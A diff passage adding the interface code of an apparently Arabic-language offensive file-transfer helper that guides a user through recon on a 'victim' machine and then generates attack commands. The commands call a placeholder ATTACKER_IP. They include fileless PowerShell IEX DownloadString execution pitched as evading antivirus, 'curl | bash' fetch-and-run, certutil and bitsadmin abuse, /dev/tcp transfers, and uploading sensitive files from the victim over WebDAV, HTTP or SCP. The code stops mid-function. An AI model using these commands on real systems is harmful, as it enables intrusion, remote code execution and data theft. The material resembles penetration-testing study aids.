+          <div class="option-btn" onclick="selectOS('linux')">
+            <i class="ti ti-brand-ubuntu opt-icon" style="color:var(--accent-orange)"></i>
+            <div class="opt-label">Linux</div>
+            <div class="opt-sub">Bash / Shell</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="assist-step2" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-arrows-exchange"></i> إيه اللي عايز تعمله؟</div>
+        <div class="option-grid">
+          <div class="option-btn" onclick="selectDir('download')">
+            <i class="ti ti-download opt-icon" style="color:var(--accent-blue)"></i>
+            <div class="opt-label">تحميل للضحية</div>
+            <div class="opt-sub">من جهازك → الضحية</div>
+          </div>
+          <div class="option-btn" onclick="selectDir('upload')">
+            <i class="ti ti-upload opt-icon" style="color:var(--accent-orange)"></i>
+            <div class="opt-label">رفع من الضحية</div>
+            <div class="opt-sub">الضحية → جهازك</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="assist-step3" style="display:none">
+      <div id="recon-container"></div>
+    </div>
+
+    <div id="assist-step4" style="display:none">
+      <div id="results-container"></div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+let state = {os: null, dir: null, constraints: [], stealthMode: false};
+
+/* ═══ DYNAMIC INPUTS ═══ */
+function updateDynamic() {
+  // After results are shown, re-render with new values
+  if (document.getElementById('assist-step4').style.display !== 'none' &&
+      document.getElementById('results-container').innerHTML.trim() !== '') {
+    applyDynamicToResults();
+  }
+}
+
+function applyDynamicToResults() {
+  const ip   = document.getElementById('dyn-ip').value.trim()   || 'ATTACKER_IP';
+  const port = document.getElementById('dyn-port').value.trim() || '8000';
+  const file = document.getElementById('dyn-file').value.trim() || 'FILE';
+  const container = document.getElementById('results-container');
+  // Replace in all cmd-code blocks (data-raw stores the original)
+  container.querySelectorAll('.cmd-code[data-raw]').forEach(el => {
+    let txt = el.getAttribute('data-raw');
+    txt = txt.replaceAll('ATTACKER_IP', ip)
+             .replaceAll('8000', port)
+             .replaceAll('FILE', file);
+    // Keep copy button
+    const btn = el.querySelector('.copy-btn');
+    el.textContent = txt;
+    if (btn) el.appendChild(btn);
+    // Update copy button target
+    if (btn) btn.onclick = (function(t){ return function(){ copyDirect(this, t); }; })(txt);
+  });
+}
+
+function copyDirect(btn, text) {
+  navigator.clipboard.writeText(text).then(() => {
+    btn.innerHTML = '<i class="ti ti-check"></i> تم!';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.innerHTML = '<i class="ti ti-copy"></i> نسخ'; btn.classList.remove('copied'); }, 2000);
+  });
+}
+
+/* ═══ STEALTH TOGGLE ═══ */
+function toggleStealth() {
+  state.stealthMode = !state.stealthMode;
+  const btn = document.getElementById('stealth-btn');
+  btn.classList.toggle('active', state.stealthMode);
+  // Show toast
+  const toast = document.createElement('div');
+  toast.style.cssText = 'position:fixed;bottom:1.5rem;left:50%;transform:translateX(-50%);background:#bc8cff20;border:1px solid #bc8cff50;border-radius:8px;padding:.6rem 1.2rem;font-size:.82rem;color:#bc8cff;z-index:9999;font-family:Cairo,sans-serif;backdrop-filter:blur(8px);transition:opacity .3s';
+  toast.innerHTML = state.stealthMode
+    ? '<i class="ti ti-ghost"></i> Stealth ON — الـ User-Agent هيتغير لـ Chrome تلقائياً'
+    : '<i class="ti ti-eye"></i> Stealth OFF — الـ User-Agent الافتراضي';
+  document.body.appendChild(toast);
+  setTimeout(() => { toast.style.opacity = '0'; setTimeout(() => toast.remove(), 300); }, 2500);
+  // Re-render results if showing
+  if (document.getElementById('assist-step4').style.display !== 'none') {
+    buildMethodsAndRender();
+  }
+}
+
+function showSection(name) {
+  document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+  document.getElementById(name + '-section').classList.add('active');
+  if (name === 'assist') resetAssist();
+}
+
+function showLearn(tab) {
+  document.querySelectorAll('.learn-content').forEach(c => c.style.display = 'none');
+  document.querySelectorAll('.learn-tab').forEach(t => t.classList.remove('active'));
+  document.getElementById('learn-' + tab).style.display = 'block';
+  event.target.classList.add('active');
+}
+
+function toggleMethod(el) {
+  el.classList.toggle('expanded');
+}
+
+function resetAssist() {
+  state = {os: null, dir: null, constraints: [], stealthMode: state.stealthMode, reconResults: {}};
+  ['assist-step1','assist-step2','assist-step3','assist-step4'].forEach((id, i) => {
+    document.getElementById(id).style.display = i === 0 ? 'block' : 'none';
+  });
+  document.querySelectorAll('.option-btn').forEach(b => b.classList.remove('selected'));
+}
+
+function selectOS(os) {
+  state.os = os;
+  document.querySelectorAll('#assist-step1 .option-btn').forEach(b => b.classList.remove('selected'));
+  event.currentTarget.classList.add('selected');
+  setTimeout(() => {
+    document.getElementById('assist-step1').style.display = 'none';
+    document.getElementById('assist-step2').style.display = 'block';
+  }, 300);
+}
+
+function selectDir(dir) {
+  state.dir = dir;
+  state.reconResults = {};
+  document.querySelectorAll('#assist-step2 .option-btn').forEach(b => b.classList.remove('selected'));
+  event.currentTarget.classList.add('selected');
+  setTimeout(() => {
+    document.getElementById('assist-step2').style.display = 'none';
+    document.getElementById('assist-step3').style.display = 'block';
+    renderReconQuiz();
+  }, 300);
+}
+
+function renderReconQuiz() {
+  const {os, dir} = state;
+  const checks = getReconChecks(os);
+  state.reconResults = {};
+  let html = `
+    <div class="card">
+      <div class="card-title"><i class="ti ti-radar" style="color:var(--accent-teal)"></i>
+        خطوة الاستطلاع — اختبر البيئة الأول
+      </div>
+      <div class="alert alert-info" style="margin-bottom:1.25rem">
+        <i class="ti ti-info-circle"></i>
+        نفّذ كل أمر على الضحية وحدد النتيجة — الأداة هتختار الطرق المناسبة تلقائياً
+      </div>`;
+
+  checks.forEach((ch, i) => {
+    html += `
+      <div id="recon-card-${i}" style="background:var(--bg-card2);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.1rem;margin-bottom:.85rem;transition:border-color .2s">
+        <div style="display:flex;align-items:flex-start;gap:.75rem;margin-bottom:.75rem">
+          <span style="background:#4a9eff20;border:1px solid #4a9eff40;border-radius:50%;width:24px;height:24px;min-width:24px;display:flex;align-items:center;justify-content:center;font-size:.78rem;font-weight:700;color:var(--accent-blue)">${i+1}</span>
+          <div style="flex:1">
+            <div style="font-weight:600;font-size:.88rem;margin-bottom:.25rem">${ch.label}</div>
+            <div style="font-size:.78rem;color:var(--text-muted);line-height:1.5"><i class="ti ti-bulb" style="color:var(--accent-yellow)"></i> ${ch.why}</div>
+          </div>
+        </div>
+        <div style="margin-bottom:.65rem">
+          <div style="font-size:.72rem;color:var(--accent-yellow);margin-bottom:.3rem;text-align:right"><i class="ti ti-terminal"></i> اكتب ده على الضحية:</div>
+          <div style="background:#0a0e1a;border:1px solid var(--border);border-radius:var(--radius);padding:.6rem .9rem;font-family:'Courier New',monospace;font-size:.8rem;color:#a9dc76;direction:ltr;text-align:left;white-space:pre-wrap;position:relative">
+            ${escHtml(ch.cmd)}<button class="copy-btn" onclick="copyCmd(this,'${escAttr(ch.cmd)}')"><i class="ti ti-copy"></i> نسخ</button>
+          </div>
+        </div>
+        <div style="display:flex;gap:.5rem;margin-top:.5rem">
+          <button onclick="setResult(${i},'pass','recon-card-${i}')" id="btn-pass-${i}"
+            style="flex:1;padding:.5rem;border-radius:var(--radius);border:1px solid #4ade8040;background:#4ade8010;color:#86efac;cursor:pointer;font-size:.8rem;font-family:inherit;transition:all .15s">
+            <i class="ti ti-check"></i> نجح ✅
+          </button>
+          <button onclick="setResult(${i},'fail','recon-card-${i}')" id="btn-fail-${i}"
+            style="flex:1;padding:.5rem;border-radius:var(--radius);border:1px solid #f8717140;background:#f8717110;color:#fca5a5;cursor:pointer;font-size:.8rem;font-family:inherit;transition:all .15s">
+            <i class="ti ti-x"></i> فشل ❌
+          </button>
+        </div>
+        <div id="recon-hint-${i}" style="display:none;margin-top:.6rem;font-size:.78rem;border-radius:var(--radius);padding:.5rem .75rem;line-height:1.6"></div>
+      </div>`;
+  });
+
+  html += `
+    <div style="margin-top:1rem;display:flex;gap:.75rem;flex-wrap:wrap;align-items:center">
+      <button class="btn btn-primary" id="btn-generate" onclick="generateFromRecon()" style="opacity:.4;pointer-events:none">
+        <i class="ti ti-sparkles"></i> شوف الطرق المناسبة
+      </button>
+      <span style="font-size:.8rem;color:var(--text-muted)" id="recon-progress">جاوب على كل الأسئلة الأول</span>
+    </div>
+    </div>`;
+
+  document.getElementById('recon-container').innerHTML = html;
+}
+
+function getReconChecks(os) {
+  if (os === 'windows') return [
+    {
+      id: 'ps',
+      label: 'هل PowerShell بيشتغل ومش مقيّد؟',
+      why: 'PowerShell أقوى أداة على Windows — لو شغّال بيفتح 5+ طرق مختلفة',
+      cmd: `powershell -c "echo psworks"`,
+      pass_hint: '✅ PowerShell شغّال — هيُفعّل طرق WebClient و IEX و Invoke-WebRequest',
+      fail_hint: '❌ PowerShell مقيّد — هنعتمد على CMD و LOLBins زي certutil و bitsadmin',
+      pass_constraints: [],
+      fail_constraints: ['no_ps']
+    },
+    {
+      id: 'http',
+      label: 'هل HTTP (بورت 8000) وصال لجهازك؟',
+      why: 'معظم الطرق بتعتمد على HTTP — لو مفتوح الموضوع بسيط',
+      cmd: `# شغّل على جهازك الأول:\npython3 -m http.server 8000\n\n# بعدين اكتب ده على الضحية:\npowershell -c "(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8000/')"\n# أو في CMD:\ncurl http://ATTACKER_IP:8000/`,
+      pass_hint: '✅ HTTP مفتوح — أسهل وأسرع الطرق متاحة',
+      fail_hint: '❌ HTTP مقفول — جرّب 443 أو SMB أو Base64',
+      pass_constraints: [],
+      fail_constraints: ['no_http']
+    },
+    {
+      id: 'https',
+      label: 'هل HTTPS (بورت 443) وصال؟',
+      why: 'بورت 443 غالباً مفتوح حتى في الأماكن المقيّدة — بديل ممتاز لـ 8000',
+      cmd: `# شغّل على جهازك:\nopenssl req -x509 -out s.pem -keyout s.pem -newkey rsa:2048 -nodes -sha256 -subj '/CN=x'\nsudo python3 -m uploadserver 443 --server-certificate s.pem\n\n# اختبر من الضحية:\npowershell -c "[Net.ServicePointManager]::ServerCertificateValidationCallback={$true}; (New-Object Net.WebClient).DownloadString('https://ATTACKER_IP/')"`,
+      pass_hint: '✅ HTTPS متاح — ممتاز للنقل الآمن',
+      fail_hint: '❌ 443 مقفول — جرّب SMB أو Base64',
+      pass_constraints: [],
+      fail_constraints: []
+    },
+    {
+      id: 'smb',
+      label: 'هل SMB (بورت 445) وصال لجهازك؟',
+      why: 'SMB ممتاز جوّة الشبكات الداخلية وبيشتغل بدون HTTP خالص',
+      cmd: `# اكتب ده على الضحية:\npowershell -c "Test-NetConnection -ComputerName ATTACKER_IP -Port 445"`,
+      pass_hint: '✅ SMB مفتوح — ممكن تستخدم impacket-smbserver وتنقل الملفات زي درايف',
+      fail_hint: '❌ SMB مقفول — جرّب WebDAV على 80 كبديل ذكي',
+      pass_constraints: [],
+      fail_constraints: ['no_smb']
+    },
+    {
+      id: 'av',
+      label: 'هل Windows Defender أو AV شغّال؟',
+      why: 'لو AV شغّال هيمسح الملفات المشبوهة — لازم نستخدم Fileless أو نشفّر',
+      cmd: `powershell -c "Get-MpComputerStatus | Select RealTimeProtectionEnabled"`,
+      pass_hint: '❌ AV شغّال (RealTimeProtectionEnabled: True) — هنستخدم Fileless في الميموري',
+      fail_hint: '✅ AV مش شغّال (False) — ممكن نحفظ الملفات على الديسك بدون مشاكل',
+      pass_constraints: ['av_active'],
+      fail_constraints: []
+    },
+    {
+      id: 'ssh',
+      label: 'هل SSH/SCP وصال لجهازك (بورت 22)؟',
+      why: 'SCP أآمن طريقة — كل الترافيك مشفر ومش بيلفت الانتباه',
+      cmd: `powershell -c "Test-NetConnection -ComputerName ATTACKER_IP -Port 22"`,
+      pass_hint: '✅ SSH متاح — SCP هيكون أولى الطرق الموصى بيها',
+      fail_hint: '❌ SSH مقفول — هنعتمد على HTTP أو SMB',
+      pass_constraints: ['ssh_allowed'],
+      fail_constraints: []
+    },
+    {
+      id: 'sensitive',
+      label: '🔐 هل البيانات حساسة وتحتاج تشفير قبل النقل؟',
+      why: 'OPSEC — لو بتنقل passwords أو private keys أو معلومات حساسة لازم تتشفر أولاً',
+      cmd: `# مش أمر تنفّذه — سؤال OPSEC فقط\n# هل الملف يحتوي credentials أو SSH keys أو sensitive data؟`,
+      pass_hint: '🔐 الداتا حساسة — هيُضاف تحذير تشفير على كل طريقة + استخدم HTTPS أو SCP فقط',
+      fail_hint: '✅ الداتا مش حساسة — كل الطرق متاحة بدون قيود إضافية',
+      pass_constraints: ['encrypt_needed'],
+      fail_constraints: []
+    }
+  ];
+
+  return [
+    {
+      id: 'wget_curl',
+      label: 'هل wget أو curl موجودين؟',
+      why: 'أسهل وأسرع طريقة على Linux — لو موجودين الموضوع خلص',
+      cmd: `which wget curl 2>/dev/null && echo "FOUND" || echo "NOT FOUND"`,
+      pass_hint: '✅ wget/curl موجودين — أسهل الطرق متاحة',
+      fail_hint: '❌ مش موجودين — هنعتمد على Python أو PHP أو /dev/tcp',
+      pass_constraints: [],
+      fail_constraints: ['no_tools']
+    },
+    {
+      id: 'http',
+      label: 'هل HTTP وصال لجهازك (بورت 8000 أو 80)؟',
+      why: 'معظم الطرق على Linux بتعتمد على HTTP',
+      cmd: `# شغّل على جهازك الأول:\npython3 -m http.server 8000\n\n# بعدين اكتب ده على الضحية:\ncurl -s --connect-timeout 4 http://ATTACKER_IP:8000/ && echo "HTTP_OPEN"\n# أو:\nwget -q --timeout=4 -O- http://ATTACKER_IP:8000/ && echo "HTTP_OPEN"`,
+      pass_hint: '✅ HTTP مفتوح — wget/curl/python كلهم شغّالين',
+      fail_hint: '❌ HTTP مقفول — جرّب 443 أو SCP أو /dev/tcp',
+      pass_constraints: [],
+      fail_constraints: ['no_http']
+    },
+    {
+      id: 'ssh',
+      label: 'هل SSH وصال لجهازك (بورت 22)؟',
+      why: 'SCP هو الأآمن والأموثوق — بينقل ملفات كبيرة بدون مشاكل',
+      cmd: `ssh -o ConnectTimeout=5 -o StrictHostKeyChecking=no USER@ATTACKER_IP "echo sshworks" 2>&1`,
+      pass_hint: '✅ SSH متاح — SCP هيكون الخيار الأول',
+      fail_hint: '❌ SSH مقفول — هنعتمد على HTTP أو Netcat',
+      pass_constraints: ['ssh_allowed'],
+      fail_constraints: []
+    },
+    {
+      id: 'nc',
+      label: 'هل Netcat موجود على الضحية؟',
+      why: 'nc بديل ممتاز لو HTTP مقفول — بيشتغل على أي بورت',
+      cmd: `which nc ncat netcat 2>/dev/null && echo "NC_FOUND" || echo "NC_NOT_FOUND"`,
+      pass_hint: '✅ Netcat موجود — ممكن نستخدمه على أي بورت متاح',
+      fail_hint: '❌ Netcat مش موجود — هنستخدم /dev/tcp المدمج في Bash كبديل',
+      pass_constraints: [],
+      fail_constraints: ['no_nc']
+    },
+    {
+      id: 'fw_inbound',
+      label: 'هل الضحية ممكن تستقبل اتصال من بره (inbound)؟',
+      why: 'لو الفايروول بيبلوك inbound — الضحية لازم تكون هي اللي تبدأ الاتصال',
+      cmd: `# شغّل على الضحية مؤقتاً:\nnc -l -p 9999 &\n# بعدين جرّب تتصل من جهازك:\nnc -zv VICTIM_IP 9999 2>&1`,
+      pass_hint: '✅ Inbound مفتوح — ممكن الضحية تفتح بورت وتستنى',
+      fail_hint: '❌ Inbound مقفول — الضحية لازم تكون هي اللي تتصل بجهازك (reverse connection)',
+      pass_constraints: [],
+      fail_constraints: ['fw_inbound']
+    },
+    {
+      id: 'sensitive',
+      label: '🔐 هل البيانات حساسة وتحتاج تشفير قبل النقل؟',
+      why: 'OPSEC — لو بتنقل /etc/shadow أو SSH keys أو credentials لازم تتشفر أولاً',
+      cmd: `# مش أمر تنفّذه — سؤال OPSEC فقط\n# هل الملف يحتوي credentials أو SSH keys أو sensitive data؟`,
+      pass_hint: '🔐 الداتا حساسة — استخدم SCP أو HTTPS فقط + فكّر في openssl enc قبل النقل',
+      fail_hint: '✅ الداتا مش حساسة — كل الطرق متاحة',
+      pass_constraints: ['encrypt_needed'],
+      fail_constraints: []
+    }
+  ];
+}
+
+function setResult(idx, result, cardId) {
+  const checks = getReconChecks(state.os);
+  const ch = checks[idx];
+  state.reconResults[idx] = result;
+
+  const card = document.getElementById(cardId);
+  const hintEl = document.getElementById(`recon-hint-${idx}`);
+  const passBtn = document.getElementById(`btn-pass-${idx}`);
+  const failBtn = document.getElementById(`btn-fail-${idx}`);
+
+  if (result === 'pass') {
+    card.style.borderColor = '#4ade8060';
+    hintEl.style.background = '#4ade8012';
+    hintEl.style.border = '1px solid #4ade8030';
+    hintEl.style.color = '#86efac';
+    hintEl.textContent = ch.pass_hint;
+    passBtn.style.background = '#4ade8030';
+    passBtn.style.borderColor = '#4ade8080';
+    passBtn.style.fontWeight = '600';
+    failBtn.style.opacity = '.4';
+    ch.pass_constraints.forEach(c => { if (!state.constraints.includes(c)) state.constraints.push(c); });
+    ch.fail_constraints.forEach(c => { state.constraints = state.constraints.filter(x => x !== c); });
+  } else {
+    card.style.borderColor = '#f8717160';
+    hintEl.style.background = '#f8717112';
+    hintEl.style.border = '1px solid #f8717130';
+    hintEl.style.color = '#fca5a5';
+    hintEl.textContent = ch.fail_hint;
+    failBtn.style.background = '#f8717130';
+    failBtn.style.borderColor = '#f8717180';
+    failBtn.style.fontWeight = '600';
+    passBtn.style.opacity = '.4';
+    ch.fail_constraints.forEach(c => { if (!state.constraints.includes(c)) state.constraints.push(c); });
+    ch.pass_constraints.forEach(c => { state.constraints = state.constraints.filter(x => x !== c); });
+  }
+
+  hintEl.style.display = 'block';
+
+  const total = checks.length;
+  const answered = Object.keys(state.reconResults).length;
+  const genBtn = document.getElementById('btn-generate');
+  const prog = document.getElementById('recon-progress');
+
+  if (answered >= total) {
+    genBtn.style.opacity = '1';
+    genBtn.style.pointerEvents = 'auto';
+    prog.textContent = '✅ كل الأسئلة اتجاوب — جاهز!';
+    prog.style.color = 'var(--accent-green)';
+  } else {
+    prog.textContent = `${answered} / ${total} اتجاوبوا`;
+    prog.style.color = 'var(--text-muted)';
+  }
+}
+
+function generateFromRecon() {
+  buildMethodsAndRender();
+}
+
+function showConstraintsAfterRecon() {
+  generateFromRecon();
+}
+
+function skipReconAndGenerate() {
+  buildMethodsAndRender();
+}
+
+function buildConstraints() {}
+
+
+function buildMethodsAndRender() {
+  const {os, dir, constraints} = state;
+  const c = constraints;
+  let methods = [];
+
+  if (os === 'windows') {
+    if (dir === 'download') {
+      if (!c.includes('no_ps') && !c.includes('no_http')) {
+        if (c.includes('av_active')) {
+          methods.push({
+            title: '⭐ PowerShell Fileless (الأفضل مع AV)',
+            priority: 1, safety: 'high',
+            tags: ['مباشر في الميموري','يتجاوز AV'],
+            attacker: `# شغّل HTTP server على جهازك\npython3 -m http.server 8000`,
+            victim: `# IEX = Invoke-Expression — بينفذ النص كـ كود PowerShell مباشرة\n# DownloadString بيجيب محتوى الملف كـ نص (مش بيحفظه على الديسك)\n# النتيجة: السكريبت بيشتغل في الـ RAM بدون ما يلمس الهارد\nIEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8000/script.ps1')\n\n# بديل باستخدام pipe:\n(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8000/script.ps1') | IEX`,
+            note: 'السكريبت بيشتغل في الميموري فقط — AV مش هيلاقي ملف يمسحه'
+          });
+        } else {
+          methods.push({
+            title: '⭐ PowerShell DownloadFile',
+            priority: 1, safety: 'high',
+            tags: ['أسرع طريقة','HTTP/HTTPS'],
+            attacker: `# شغّل HTTP server على جهازك في نفس الفولدر اللي فيه الملف\npython3 -m http.server 8000\n# هيبدأ يستقبل على 0.0.0.0:8000`,
+            victim: `# Net.WebClient هو الـ class اللي بيتعامل مع الشبكة في .NET\n# DownloadFile بياخد URL المصدر وبعدين مسار الحفظ على الجهاز\n(New-Object Net.WebClient).DownloadFile(\n    'http://ATTACKER_IP:8000/FILE',   # URL الملف على جهازك\n    'C:\\Users\\Public\\FILE'           # مكان الحفظ على الضحية\n)`,
+            note: null
+          });
+          methods.push({
+            title: 'Invoke-WebRequest',
+            priority: 2, safety: 'high',
+            tags: ['iwr/curl/wget','بديل'],
+            attacker: `python3 -m http.server 8000`,
+            victim: `Invoke-WebRequest http://ATTACKER_IP:8000/FILE -OutFile C:\\Temp\\FILE\n# لو IE error:\nInvoke-WebRequest http://ATTACKER_IP:8000/FILE -UseBasicParsing -OutFile C:\\Temp\\FILE`,
+            note: null
+          });
+        }
+      }
+      if (!c.includes('no_smb')) {
+        methods.push({
+          title: 'SMB Download (Impacket)',
+          priority: 2, safety: 'medium',
+          tags: ['داخل الشبكة','بدون HTTP'],
+          attacker: `# impacket-smbserver بيعمل SMB share وهمي على جهازك\n# share = اسم الـ share (ممكن تغيره لأي اسم)\n# -smb2support = دعم SMBv2 (مطلوب في ويندوز الحديث)\n# -user/-password = لتجنب رفض Guest access\nsudo impacket-smbserver share -smb2support /tmp/share -user test -password test`,
+          victim: `# net use بيربط الـ share كـ درايف محلي (n:)\nnet use n: \\\\ATTACKER_IP\\share /user:test test\n\n# دلوقتي بتتعامل معاه زي درايف عادي\ncopy n:\\FILE C:\\Users\\Public\\FILE`,
+          note: null
+        });
+      }
+      if (!c.includes('no_smb') && c.includes('no_http')) {
+        methods.push({
+          title: 'WebDAV (SMB عبر HTTP)',
+          priority: 2, safety: 'medium',
+          tags: ['يتجاوز قفل 445','يشتغل على 80'],
+          attacker: `sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous`,
+          victim: `copy \\\\ATTACKER_IP\\DavWWWRoot\\FILE C:\\Users\\Public\\FILE`,
+          note: 'بيشتغل حتى لو SMB مقفول لأنه بيمر على HTTP'
+        });
+      }
+      if (c.includes('no_tools') || c.includes('no_http')) {
+        methods.push({
+          title: 'Base64 Encode/Decode (بدون شبكة)',
+          priority: 3, safety: 'high',
+          tags: ['بدون اتصال شبكة','للملفات الصغيرة'],
+          attacker: `cat FILE | base64 -w 0; echo`,
+          victim: `[IO.File]::WriteAllBytes("C:\\Users\\Public\\FILE", [Convert]::FromBase64String("BASE64_HERE"))`,
+          note: 'انسخ الـ Base64 يدوياً وحطه في الـ PowerShell — حد أقصى ~8KB في CMD'
+        });
+      }
+      if (c.includes('av_active') || c.includes('no_ps')) {
+        methods.push({
+          title: 'Certutil (LOLBIN) — ⚠️ مكتشف بـ AMSI',
+          priority: 4, safety: 'low',
+          tags: ['LOLBIN','مكتشف بـ AMSI'],
+          attacker: `python3 -m http.server 8000`,
+          victim: `certutil.exe -verifyctl -split -f http://ATTACKER_IP:8000/FILE`,
+          note: '⚠️ محكوم عليه بالـ AMSI — استخدمه فقط لو AMSI معطل'
+        });
+        methods.push({
+          title: 'Bitsadmin / BITS Transfer (LOLBIN)',
+          priority: 3, safety: 'medium',
+          tags: ['LOLBIN','يشتغل في الخلفية'],
+          attacker: `python3 -m http.server 8000`,
+          victim: `bitsadmin /transfer job /priority foreground http://ATTACKER_IP:8000/FILE C:\\Temp\\FILE\n# أو PowerShell:\nImport-Module bitstransfer; Start-BitsTransfer -Source "http://ATTACKER_IP:8000/FILE" -Destination "C:\\Temp\\FILE"`,
+          note: null
+        });
+      }
+      if (c.includes('ssh_allowed')) {
+        methods.push({
+          title: 'SCP عبر SSH',
+          priority: 1, safety: 'high',
+          tags: ['مشفر','آمن جداً'],
+          attacker: null,
+          victim: `scp USER@ATTACKER_IP:/path/to/FILE C:\\Users\\Public\\FILE`,
+          note: 'الأكثر أماناً — كل الترافيك مشفر'
+        });
+      }
+    } else {
+      if (!c.includes('no_http')) {
+        methods.push({
+          title: '⭐ PowerShell Upload عبر uploadserver',
+          priority: 1, safety: 'high',
+          tags: ['HTTP POST','سهل الإعداد'],
+          attacker: `pip3 install uploadserver\npython3 -m uploadserver 8000`,
+          victim: `IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1')\nInvoke-FileUpload -Uri http://ATTACKER_IP:8000/upload -File C:\\sensitive.txt`,
+          note: null
+        });
+        methods.push({
+          title: 'Base64 Upload عبر Netcat',
+          priority: 2, safety: 'high',
+          tags: ['Base64','بدون أدوات إضافية'],
+          attacker: `nc -lvnp 8000`,
+          victim: `$b64 = [System.convert]::ToBase64String((Get-Content -Path 'C:\\file.txt' -Encoding Byte))\nInvoke-WebRequest -Uri http://ATTACKER_IP:8000/ -Method POST -Body $b64`,
+          note: `على جهازك بعد الاستقبال:\necho BASE64 | base64 -d -w 0 > file.txt`
+        });
+      }
+      if (!c.includes('no_smb')) {
+        methods.push({
+          title: 'SMB Upload عبر WebDAV',
+          priority: 2, safety: 'medium',
+          tags: ['SMB على HTTP','يعمل مع فايروول'],
+          attacker: `# wsgidav بيعمل WebDAV server — بروتوكول HTTP extension\n# الويندوز بيعرف يكلمه كأنه SMB share عادي\n# --root=/tmp = المجلد اللي هتتحفظ فيه الملفات\n# --auth=anonymous = بدون يوزر وباسوورد\nsudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous`,
+          victim: `# DavWWWRoot = كلمة سحرية الويندوز بيعرفها\n# بيتصل بالـ WebDAV server مباشرة كأنه network share\ncopy C:\\Users\\Admin\\sensitive.txt \\\\ATTACKER_IP\\DavWWWRoot\\\n\n# أو لو عندك subfolder على السيرفر:\ncopy C:\\file.txt \\\\ATTACKER_IP\\sharefolder\\`,
+          note: null
+        });
+      }
+      if (c.includes('ssh_allowed')) {
+        methods.push({
+          title: '⭐ SCP Upload (الأآمن)',
+          priority: 1, safety: 'high',
+          tags: ['مشفر','موثوق'],
+          attacker: `sudo systemctl start ssh`,
+          victim: `scp C:\\Users\\Admin\\file.txt USER@ATTACKER_IP:/home/USER/`,
+          note: null
+        });
+      }
+    }
+  } else {
+    if (dir === 'download') {
+      if (!c.includes('no_http')) {
+        if (!c.includes('no_tools')) {
+          methods.push({
+            title: '⭐ wget / curl',
+            priority: 1, safety: 'high',
+            tags: ['الأسرع','الأسهل'],
+            attacker: `python3 -m http.server 8000`,
+            victim: `wget http://ATTACKER_IP:8000/FILE -O /tmp/FILE\n# أو:\ncurl -o /tmp/FILE http://ATTACKER_IP:8000/FILE`,
+            note: null
+          });
+          methods.push({
+            title: 'Fileless — تنفيذ بدون حفظ',
+            priority: 2, safety: 'high',
+            tags: ['في الميموري','يتجاوز AV'],
+            attacker: `python3 -m http.server 8000`,
+            victim: `curl http://ATTACKER_IP:8000/script.sh | bash\n# أو:\nwget -qO- http://ATTACKER_IP:8000/script.py | python3`,
+            note: null
+          });
+        } else {
+          methods.push({
+            title: 'Python Download (بديل wget)',
+            priority: 2, safety: 'high',
+            tags: ['بدون wget/curl','Python فقط'],
+            attacker: `python3 -m http.server 8000`,
+            victim: `python3 -c 'import urllib.request;urllib.request.urlretrieve("http://ATTACKER_IP:8000/FILE","FILE")'`,
+            note: null
+          });
+          methods.push({
+            title: 'PHP Download',
+            priority: 3, safety: 'high',
+            tags: ['لو PHP موجود'],
+            attacker: `python3 -m http.server 8000`,
+            victim: `php -r '$file = file_get_contents("http://ATTACKER_IP:8000/FILE"); file_put_contents("FILE",$file);'`,
+            note: null
+          });
+        }
+      }
+      if (c.includes('no_tools') || c.includes('no_http')) {
+        methods.push({
+          title: '/dev/tcp — Bash فقط بدون أدوات',
+          priority: 2, safety: 'medium',
+          tags: ['Bash built-in','لو مفيش أي أداة'],
+          attacker: `# شغّل HTTP server بسيط على جهازك\npython3 -m http.server 80`,
+          victim: `# exec 3<>/dev/tcp/... = بيفتح TCP connection ويحطه في file descriptor رقم 3\n# <> = للقراءة والكتابة\nexec 3<>/dev/tcp/ATTACKER_IP/80\n\n# ابعت HTTP GET request على الـ connection ده\necho -e "GET /FILE HTTP/1.1\\n\\n">&3\n\n# استقبل الرد من الـ connection واحفظه في ملف\ncat <&3 > /tmp/FILE`,
+          note: 'يشتغل مع Bash 2.04+ مع --enable-net-redirections — موجود في معظم الأنظمة'
+        });
+        methods.push({
+          title: 'Base64 Copy/Paste',
+          priority: 3, safety: 'high',
+          tags: ['بدون شبكة','يدوي'],
+          attacker: `cat FILE | base64 -w 0; echo`,
+          victim: `echo 'BASE64_HERE' | base64 -d > /tmp/FILE`,
+          note: null
+        });
+      }
+      if (c.includes('ssh_allowed')) {
+        methods.push({
+          title: '⭐ SCP Download',
+          priority: 1, safety: 'high',
+          tags: ['مشفر','موثوق'],
+          attacker: null,
+          victim: `# scp = Secure Copy — بيشتغل فوق SSH (بورت 22)\n# الصيغة: scp USER@HOST:/مسار_المصدر /مسار_الوجهة\n# النقطة (.) في الآخر = الفولدر الحالي\nscp USER@ATTACKER_IP:/path/to/FILE /tmp/FILE`,
+          note: 'كل الترافيك مشفر تلقائياً عبر SSH'
+        });
+      }
+      if (!c.includes('no_nc')) {
+        methods.push({
+          title: 'Netcat Download',
+          priority: 3, safety: 'medium',
+          tags: ['بدون HTTP','TCP مباشر'],
+          attacker: `# -l = listen mode (استنى اتصال)\n# -p 443 = افتح على بورت 443 (HTTPS — غالباً مسموح بيه)\n# -q 0 = اقفل الاتصال فور ما الإرسال يخلص\n# < FILE = ابعت محتوى الملف ده على الاتصال\nsudo nc -l -p 443 -q 0 < FILE\n\n# أو بـ Ncat (--send-only بدل -q 0):\nsudo ncat -l -p 443 --send-only < FILE`,
+          victim: `# اتصل بجهاز الأتاكر على بورت 443 واستقبل البيانات في ملف\nnc ATTACKER_IP 443 > FILE\n\n# لو مفيش nc على الضحية — استخدم /dev/tcp المدمج في Bash:\n# /dev/tcp/HOST/PORT = TCP connection مباشر عبر Bash\ncat < /dev/tcp/ATTACKER_IP/443 > FILE`,
+          note: null
+        });
+      }
+    } else {
+      if (!c.includes('no_http')) {
+        methods.push({
